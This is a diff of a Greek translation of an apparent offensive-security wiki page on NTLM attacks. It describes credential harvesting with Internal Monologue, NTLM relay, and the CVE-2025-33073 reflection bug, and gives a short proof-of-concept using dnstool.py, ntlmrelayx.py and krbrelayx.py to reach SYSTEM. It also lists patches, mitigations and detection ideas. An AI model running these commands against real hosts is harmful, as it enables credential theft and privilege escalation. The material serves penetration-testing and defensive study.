-Η επίθεση Internal Monologue είναι μια διακριτική τεχνική εξαγωγής διαπιστευτηρίων, η οποία επιτρέπει σε έναν εισβολέα να ανακτήσει NTLM hashes από το μηχάνημα ενός θύματος **χωρίς να αλληλεπιδρά άμεσα με τη διεργασία LSASS**. Σε αντίθεση με το Mimikatz, το οποίο διαβάζει hashes απευθείας από τη μνήμη και συχνά μπλοκάρεται από λύσεις ασφάλειας endpoint ή το Credential Guard, αυτή η επίθεση αξιοποιεί **τοπικές κλήσεις προς το πακέτο ελέγχου ταυτότητας NTLM (MSV1_0) μέσω του Security Support Provider Interface (SSPI)**. Αρχικά, ο εισβολέας **υποβαθμίζει τις ρυθμίσεις NTLM** (π.χ. LMCompatibilityLevel, NTLMMinClientSec, RestrictSendingNTLMTraffic), ώστε να επιτρέπεται το NetNTLMv1. Έπειτα, υποδύεται υπάρχοντα user tokens που αποκτά από διεργασίες σε εκτέλεση και ενεργοποιεί τοπικά τον έλεγχο ταυτότητας NTLM για να δημιουργήσει απαντήσεις NetNTLMv1 χρησιμοποιώντας ένα γνωστό challenge.<sup>[[4]](#references)</sup>
+Η επίθεση Internal Monologue είναι μια αθέατη τεχνική εξαγωγής διαπιστευτηρίων που επιτρέπει σε έναν εισβολέα να ανακτήσει κατακερματισμούς NTLM από το μηχάνημα ενός θύματος **χωρίς να αλληλεπιδρά άμεσα με τη διεργασία LSASS**. Σε αντίθεση με το Mimikatz, το οποίο διαβάζει κατακερματισμούς απευθείας από τη μνήμη και συχνά αποκλείεται από λύσεις ασφάλειας τελικών σημείων ή το Credential Guard, αυτή η επίθεση αξιοποιεί **τοπικές κλήσεις στο πακέτο ελέγχου ταυτότητας NTLM (MSV1_0) μέσω της διεπαφής SSPI (Security Support Provider Interface)**. Ο εισβολέας αρχικά **υποβαθμίζει τις ρυθμίσεις NTLM** (π.χ. LMCompatibilityLevel, NTLMMinClientSec, RestrictSendingNTLMTraffic), ώστε να επιτρέπεται το NetNTLMv1. Στη συνέχεια, πλαστοπροσωπεί υπάρχοντα διακριτικά χρηστών που αποκτήθηκαν από εκτελούμενες διεργασίες και ενεργοποιεί τοπικά τον έλεγχο ταυτότητας NTLM, για να δημιουργήσει αποκρίσεις NetNTLMv1 χρησιμοποιώντας μια γνωστή πρόκληση.<sup>[[4]](#references)</sup>
 
-Αφού καταγράψει αυτές τις απαντήσεις NetNTLMv1, ο εισβολέας μπορεί να ανακτήσει γρήγορα τα αρχικά NTLM hashes χρησιμοποιώντας **προϋπολογισμένους rainbow tables**, επιτρέποντας περαιτέρω επιθέσεις Pass-the-Hash για lateral movement. Κρίσιμο είναι ότι η επίθεση Internal Monologue παραμένει διακριτική, επειδή δεν δημιουργεί κίνηση δικτύου, δεν εισάγει κώδικα και δεν προκαλεί άμεση αποτύπωση της μνήμης, γεγονός που δυσκολεύει τον εντοπισμό της σε σύγκριση με παραδοσιακές μεθόδους όπως το Mimikatz.
+Αφού καταγράψει αυτές τις αποκρίσεις NetNTLMv1, ο εισβολέας μπορεί να ανακτήσει γρήγορα τους αρχικούς κατακερματισμούς NTLM χρησιμοποιώντας **προϋπολογισμένους πίνακες rainbow**, διευκολύνοντας περαιτέρω επιθέσεις Pass-the-Hash για πλευρική μετακίνηση. Είναι σημαντικό ότι η επίθεση Internal Monologue παραμένει αθέατη, επειδή δεν δημιουργεί κίνηση δικτύου, δεν εισάγει κώδικα και δεν προκαλεί άμεσες αποτυπώσεις μνήμης, γεγονός που δυσκολεύει τον εντοπισμό της από τους αμυνόμενους σε σύγκριση με παραδοσιακές μεθόδους όπως το Mimikatz.
 
-Αν το NetNTLMv1 δεν γίνεται αποδεκτό λόγω επιβεβλημένων πολιτικών ασφαλείας, ο εισβολέας ενδέχεται να μην καταφέρει να ανακτήσει απάντηση NetNTLMv1.
+Αν το NetNTLMv1 δεν γίνεται αποδεκτό λόγω επιβεβλημένων πολιτικών ασφαλείας, ο εισβολέας ενδέχεται να μην καταφέρει να ανακτήσει απόκριση NetNTLMv1.
 
-Για την αντιμετώπιση αυτής της περίπτωσης, το εργαλείο Internal Monologue ενημερώθηκε: αποκτά δυναμικά ένα server token χρησιμοποιώντας το `AcceptSecurityContext()` ώστε να συνεχίσει να **καταγράφει απαντήσεις NetNTLMv2** αν αποτύχει το NetNTLMv1. Παρότι το NetNTLMv2 είναι πολύ δυσκολότερο να παραβιαστεί, εξακολουθεί να προσφέρει δυνατότητα για επιθέσεις relay ή offline brute-force σε περιορισμένες περιπτώσεις.
+Για την αντιμετώπιση αυτής της περίπτωσης, το εργαλείο Internal Monologue ενημερώθηκε: αποκτά δυναμικά ένα διακριτικό διακομιστή χρησιμοποιώντας το `AcceptSecurityContext()`, ώστε να μπορεί και πάλι να **καταγράψει αποκρίσεις NetNTLMv2** αν αποτύχει το NetNTLMv1. Παρότι το NetNTLMv2 είναι πολύ δυσκολότερο να παραβιαστεί, εξακολουθεί να ανοίγει τον δρόμο για επιθέσεις αναμετάδοσης ή, σε περιορισμένες περιπτώσεις, για επιθέσεις ωμής βίας εκτός σύνδεσης.
 
-Το PoC βρίσκεται στο **[https://github.com/eladshamir/Internal-Monologue](https://github.com/eladshamir/Internal-Monologue)**.<sup>[[4]](#references)</sup>
+Μπορείτε να βρείτε το PoC στο **[https://github.com/eladshamir/Internal-Monologue](https://github.com/eladshamir/Internal-Monologue)**.<sup>[[4]](#references)</sup>
 
-## NTLM Relay και Responder
+## <span class="translation-source-anchor" id="ntlm-relay-and-responder"></span>Αναμετάδοση NTLM και Responder
 
-**Διαβάστε εδώ έναν πιο αναλυτικό οδηγό για την εκτέλεση αυτών των επιθέσεων:**
+**Διαβάστε εδώ έναν αναλυτικό οδηγό για την εκτέλεση αυτών των επιθέσεων:**
 
 
 {{#ref}}
 ../../generic-methodologies-and-resources/pentesting-network/spoofing-llmnr-nbt-ns-mdns-dns-and-wpad-and-relay-attacks.md
 {{#endref}}
 
-## Ανάλυση NTLM challenges από καταγραφή δικτύου
+## <span class="translation-source-anchor" id="parse-ntlm-challenges-from-a-network-capture"></span>Ανάλυση προκλήσεων NTLM από καταγραφή δικτυακής κίνησης
 
-**Μπορείτε να χρησιμοποιήσετε το** [**https://github.com/mlgualtieri/NTLMRawUnHide**](https://github.com/mlgualtieri/NTLMRawUnHide)
+**Μπορείτε να χρησιμοποιήσετε** [**https://github.com/mlgualtieri/NTLMRawUnHide**](https://github.com/mlgualtieri/NTLMRawUnHide)
 
-## NTLM & Kerberos *Reflection* μέσω Serialized SPNs (CVE-2025-33073)
+## <span class="translation-source-anchor" id="ntlm--kerberos-reflection-via-serialized-spns-cve-2025-33073"></span>NTLM και Kerberos *ανακλάσεις* μέσω σειριοποιημένων SPN (CVE-2025-33073)
 
-Τα Windows περιλαμβάνουν αρκετούς μηχανισμούς μετριασμού που προσπαθούν να αποτρέψουν επιθέσεις *reflection*, κατά τις οποίες ένας έλεγχος ταυτότητας NTLM (ή Kerberos) που ξεκινά από έναν host αναμεταδίδεται πίσω στον **ίδιο** host για την απόκτηση δικαιωμάτων SYSTEM.  
+Τα Windows περιλαμβάνουν αρκετούς μηχανισμούς μετριασμού που επιχειρούν να αποτρέψουν επιθέσεις *ανάκλασης* , κατά τις οποίες ένας έλεγχος ταυτότητας NTLM (ή Kerberos) που προέρχεται από έναν κεντρικό υπολογιστή αναμεταδίδεται πίσω στον **ίδιο** κεντρικό υπολογιστή, ώστε να αποκτηθούν δικαιώματα SYSTEM.  
 
-Η Microsoft διέκοψε τις περισσότερες δημόσιες αλυσίδες με τα MS08-068 (SMB→SMB), MS09-013 (HTTP→SMB), MS15-076 (DCOM→DCOM) και με μεταγενέστερες ενημερώσεις κώδικα. Ωστόσο, το **CVE-2025-33073** δείχνει ότι η προστασία μπορεί και πάλι να παρακαμφθεί με κατάχρηση του τρόπου με τον οποίο ο **SMB client περικόπτει τα Service Principal Names (SPNs)** που περιέχουν *marshalled* (serialized) target-info.<sup>[[5]](#references)[[6]](#references)</sup>
+Η Microsoft διέκοψε τις περισσότερες γνωστές αλυσίδες με τα MS08-068 (SMB→SMB), MS09-013 (HTTP→SMB), MS15-076 (DCOM→DCOM) και μεταγενέστερες ενημερώσεις κώδικα, ωστόσο, το **CVE-2025-33073** δείχνει ότι οι προστασίες μπορούν ακόμη να παρακαμφθούν μέσω της κατάχρησης του τρόπου με τον οποίο ο **πελάτης SMB περικόπτει τα Service Principal Names (SPN)** που περιέχουν *marshalled* (σειριοποιημένες) πληροφορίες προορισμού.<sup>[[5]](#references)[[6]](#references)</sup>
 
-### TL;DR για το σφάλμα
-1. Ένας εισβολέας καταχωρίζει μια **DNS A-record** της οποίας η ετικέτα κωδικοποιεί ένα marshalled SPN – π.χ.
+### <span class="translation-source-anchor" id="tldr-of-the-bug"></span>Συνοπτικά για το σφάλμα
+1. Ένας εισβολέας καταχωρίζει μια **εγγραφή DNS A** της οποίας η ετικέτα κωδικοποιεί ένα marshalled SPN – π.χ.
    `srv11UWhRCAAAAAAAAAAAAAAAAAAAAAAAAAAAAwbEAYBAAAA → 10.10.10.50`
-2. Το θύμα εξαναγκάζεται να πραγματοποιήσει έλεγχο ταυτότητας σε αυτό το hostname (PetitPotam, DFSCoerce κ.λπ.).
-3. Όταν ο SMB client περνά τη συμβολοσειρά προορισμού `cifs/srv11UWhRCAAAAA…` στην `lsasrv!LsapCheckMarshalledTargetInfo`, η κλήση στο `CredUnmarshalTargetInfo` **αφαιρεί** το serialized blob, αφήνοντας **`cifs/srv1`**.
-4. Στη συνέχεια, η `msv1_0!SspIsTargetLocalhost` (ή η αντίστοιχη Kerberos) θεωρεί ότι ο προορισμός είναι *localhost*, επειδή το σύντομο τμήμα του hostname ταιριάζει με το όνομα του υπολογιστή (`SRV1`).
-5. Κατά συνέπεια, ο server ορίζει το `NTLMSSP_NEGOTIATE_LOCAL_CALL` και εισάγει το **SYSTEM access-token του LSASS** στο context (για το Kerberos δημιουργείται ένα subsession key με σήμανση SYSTEM).
-6. Η αναμετάδοση αυτού του ελέγχου ταυτότητας με `ntlmrelayx.py` **ή** `krbrelayx.py` παρέχει πλήρη δικαιώματα SYSTEM στον ίδιο host.<sup>[[5]](#references)</sup>
+2. Το θύμα εξαναγκάζεται να πραγματοποιήσει έλεγχο ταυτότητας σε αυτό το όνομα κεντρικού υπολογιστή (PetitPotam, DFSCoerce κ.λπ.).
+3. Όταν ο πελάτης SMB περνά τη συμβολοσειρά προορισμού `cifs/srv11UWhRCAAAAA…` στο `lsasrv!LsapCheckMarshalledTargetInfo`, η κλήση στο `CredUnmarshalTargetInfo` **αφαιρεί** το σειριοποιημένο blob, αφήνοντας το **`cifs/srv1`**.
+4. Η `msv1_0!SspIsTargetLocalhost` (ή το αντίστοιχο στοιχείο του Kerberos) θεωρεί πλέον ότι ο προορισμός είναι *localhost* , επειδή το σύντομο τμήμα του ονόματος κεντρικού υπολογιστή αντιστοιχεί στο όνομα του υπολογιστή (`SRV1`).
+5. Κατά συνέπεια, ο διακομιστής ορίζει το `NTLMSSP_NEGOTIATE_LOCAL_CALL` και εισάγει το **διακριτικό πρόσβασης SYSTEM του LSASS** στο περιβάλλον (για το Kerberos δημιουργείται ένα κλειδί υποσυνεδρίας με σήμανση SYSTEM).
+6. Η αναμετάδοση αυτού του ελέγχου ταυτότητας με το `ntlmrelayx.py` **ή** το `krbrelayx.py` παρέχει πλήρη δικαιώματα SYSTEM στον ίδιο κεντρικό υπολογιστή.<sup>[[5]](#references)</sup>
 
-### Γρήγορο PoC
+### <span class="translation-source-anchor" id="quick-poc"></span>Γρήγορο PoC
 ```bash
 # Add malicious DNS record
 dnstool.py -u 'DOMAIN\\user' -p 'pass' 10.10.10.1 \
@@ -332,31 +332,31 @@ ntlmrelayx.py -t TARGET.DOMAIN.LOCAL -smb2support
 krbrelayx.py -t TARGET.DOMAIN.LOCAL -smb2support
 ```
 
-### Ενημερώσεις κώδικα και μετριασμοί
-* Το KB patch για το **CVE-2025-33073** προσθέτει έναν έλεγχο στο `mrxsmb.sys::SmbCeCreateSrvCall`, ο οποίος αποκλείει κάθε σύνδεση SMB όταν ο στόχος περιέχει marshalled info (`CredUnmarshalTargetInfo` ≠ `STATUS_INVALID_PARAMETER`).<sup>[[5]](#references)[[6]](#references)</sup>
-* Επιβάλετε **SMB signing** στους προορισμούς SMB relay. Για άλλους προορισμούς, αξιολογήστε τις απαιτήσεις signing ή Extended Protection του αντίστοιχου πρωτοκόλλου, καθώς και το επίπεδο ενημερώσεων κώδικα· το SMB signing από μόνο του δεν καθορίζει αν είναι εφικτό ένα HTTPS WinRM relay.
-* Παρακολουθείτε εγγραφές DNS που μοιάζουν με `*<base64>...*` και αποκλείετε διανύσματα coercion (PetitPotam, DFSCoerce, AuthIP...).
+### <span class="translation-source-anchor" id="patch--mitigations"></span>Ενημέρωση κώδικα και μέτρα μετριασμού
+* Η ενημέρωση κώδικα KB για το **CVE-2025-33073** προσθέτει έναν έλεγχο στο `mrxsmb.sys::SmbCeCreateSrvCall`, ο οποίος αποκλείει κάθε σύνδεση SMB της οποίας ο προορισμός περιέχει marshalled πληροφορίες (`CredUnmarshalTargetInfo` ≠ `STATUS_INVALID_PARAMETER`).<sup>[[5]](#references)[[6]](#references)</sup>
+* Επιβάλετε την **υπογραφή SMB** στους προορισμούς αναμετάδοσης SMB. Για άλλους προορισμούς, αξιολογήστε τις απαιτήσεις υπογραφής ή Extended Protection του αντίστοιχου πρωτοκόλλου, καθώς και το επίπεδο ενημερώσεων κώδικα· η υπογραφή SMB από μόνη της δεν καθορίζει αν είναι δυνατή η αναμετάδοση HTTPS WinRM.
+* Παρακολουθείτε εγγραφές DNS που μοιάζουν με `*<base64>...*` και αποκλείετε τους φορείς εξαναγκασμού (PetitPotam, DFSCoerce, AuthIP...).
 
-### Ιδέες ανίχνευσης
-* Καταγραφές δικτύου με `NTLMSSP_NEGOTIATE_LOCAL_CALL`, όπου η IP του client ≠ IP του server.
-* Kerberos AP-REQ που περιέχει subsession key και principal client ίσο με το hostname.
-* Συνδέσεις SYSTEM στα Windows Event 4624/4648, ακολουθούμενες αμέσως από απομακρυσμένες εγγραφές SMB από τον ίδιο host.<sup>[[5]](#references)</sup>
+### <span class="translation-source-anchor" id="detection-ideas"></span>Ιδέες για ανίχνευση
+* Καταγραφές δικτύου με `NTLMSSP_NEGOTIATE_LOCAL_CALL`, όπου η IP του πελάτη ≠ η IP του διακομιστή.
+* Μήνυμα Kerberos AP-REQ που περιέχει κλειδί υποσυνεδρίας και όνομα αρχής πελάτη ίδιο με το όνομα του κεντρικού υπολογιστή.
+* Συνδέσεις SYSTEM στα συμβάντα Windows 4624/4648, ακολουθούμενες αμέσως από απομακρυσμένες εγγραφές SMB από τον ίδιο κεντρικό υπολογιστή.<sup>[[5]](#references)</sup>
 
-Ένα DNS name με serialized target information μπορεί επίσης να κατευθύνει την authentication που προκλήθηκε μέσω coercion προς έναν attacker, για ένα **cross-protocol relay** σε endpoint web enrollment του AD CS. Αυτό είναι διαφορετικό αποτέλεσμα από το same-host reflection: οι [προϋποθέσεις enrollment του ESC8](../active-directory-methodology/ad-certificates/domain-escalation.md#ntlm-relay-to-ad-cs-http-endpoints--esc8), τα δικαιώματα εγγραφής DNS, μια διαδρομή coercion και το επίπεδο ενημερώσεων κώδικα του στόχου πρέπει να αξιολογηθούν ανεξάρτητα.
+Ένα όνομα DNS με σειριοποιημένες πληροφορίες προορισμού μπορεί επίσης να κατευθύνει τον εξαναγκασμένο έλεγχο ταυτότητας προς έναν εισβολέα, για **αναμετάδοση μεταξύ πρωτοκόλλων** σε ένα τελικό σημείο web enrollment του AD CS. Αυτό είναι διαφορετικό αποτέλεσμα από την ανακλαστική επίθεση στον ίδιο κεντρικό υπολογιστή: οι [προϋποθέσεις enrollment ESC8](../active-directory-methodology/ad-certificates/domain-escalation.md#ntlm-relay-to-ad-cs-http-endpoints--esc8), τα δικαιώματα εγγραφής DNS, μια διαδρομή εξαναγκασμού και το επίπεδο ενημερώσεων κώδικα του προορισμού πρέπει να αξιολογηθούν ανεξάρτητα.
 
-Για την παραλλαγή local reflection του **Μαρτίου 2026**, η οποία καταχράται **SMB arbitrary ports** και **TCP connection reuse** για να αποκτήσει πρόσβαση ως `NT AUTHORITY\SYSTEM`, δείτε:
+Για την παραλλαγή τοπικής ανάκλασης του **Μαρτίου 2026** , η οποία καταχράται τις **αυθαίρετες θύρες SMB** και την **επαναχρησιμοποίηση σύνδεσης TCP** για να αποκτήσει πρόσβαση στο `NT AUTHORITY\SYSTEM`, δείτε:
 
 {{#ref}}
 ../windows-local-privilege-escalation/local-ntlm-reflection-via-smb-arbitrary-port.md
 {{#endref}}
 
 ## <span class="translation-source-anchor" id="references"></span>Πηγές
-- [1] [evilmog/ntlmv1-multi – Πολυεργαλείο NTLMv1](https://github.com/evilmog/ntlmv1-multi)
-- [2] [Παραδείγματα hash του Hashcat – NetNTLMv2 (mode 5600)](https://hashcat.net/wiki/doku.php?id=example_hashes)
-- [3] [Kevin-Robertson/Invoke-TheHash – Βοηθητικά εργαλεία PowerShell Pass The Hash](https://github.com/Kevin-Robertson/Invoke-TheHash)
-- [4] [Internal Monologue Attack: Ανάκτηση NTLM Hashes χωρίς πρόσβαση στο LSASS](https://github.com/eladshamir/Internal-Monologue)
-- [5] [Το NTLM Reflection πέθανε, ζήτω το NTLM Reflection!](https://www.synacktiv.com/en/publications/ntlm-reflection-is-dead-long-live-ntlm-reflection-an-in-depth-analysis-of-cve-2025)
+- [1] [evilmog/ntlmv1-multi – Εργαλείο πολλαπλών χρήσεων NTLMv1](https://github.com/evilmog/ntlmv1-multi)
+- [2] [Παραδείγματα hash του Hashcat – NetNTLMv2 (λειτουργία 5600)](https://hashcat.net/wiki/doku.php?id=example_hashes)
+- [3] [Kevin-Robertson/Invoke-TheHash – βοηθητικά εργαλεία PowerShell για Pass The Hash](https://github.com/Kevin-Robertson/Invoke-TheHash)
+- [4] [Επίθεση Internal Monologue: ανάκτηση κατακερματισμών NTLM χωρίς πρόσβαση στο LSASS](https://github.com/eladshamir/Internal-Monologue)
+- [5] [Η ανακατεύθυνση NTLM είναι νεκρή, ζήτω η ανακατεύθυνση NTLM!](https://www.synacktiv.com/en/publications/ntlm-reflection-is-dead-long-live-ntlm-reflection-an-in-depth-analysis-of-cve-2025)
 - [6] [MSRC – CVE-2025-33073](https://msrc.microsoft.com/update-guide/vulnerability/CVE-2025-33073)
-- [7] [Cracking ενός NTLMv2 Hash – 801Labs (Internet Archive)](https://web.archive.org/web/20211206031936/http://www.801labs.org/research-portal/post/cracking-an-ntlmv2-hash/)
+- [7] [Παραβίαση κατακερματισμού NTLMv2 – 801Labs (Internet Archive)](https://web.archive.org/web/20211206031936/http://www.801labs.org/research-portal/post/cracking-an-ntlmv2-hash/)
 
 {{#include ../../banners/hacktricks-training.md}}
